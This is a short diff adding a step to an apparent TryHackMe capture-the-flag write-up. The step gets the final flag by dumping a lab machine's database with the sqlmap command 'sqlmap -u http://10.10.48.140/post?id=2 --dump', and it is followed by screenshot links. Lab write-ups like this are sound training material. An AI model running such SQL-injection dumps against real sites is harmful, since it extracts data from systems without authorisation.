@@ -108,6 +108,28 @@ result is the first flag . tatataaaaaaaaaaa
 
 
 
+last Flag is dump all of data by using dump arguments in sqlmap 
+
+
+
+sqlmap -u http://10.10.48.140/post?id=2 --dump
+
+
+
+
+
+
+![last](https://github.com/KA4KA4/TryHackMe/assets/101402676/d675e3f4-5407-4e96-907e-8077d49fa21d)
+
+
+
+
+
+
+![flag5](https://github.com/KA4KA4/TryHackMe/assets/101402676/3e7023ef-183b-408b-8e26-2d08891a9a0a)
+
+
+
 
 
 
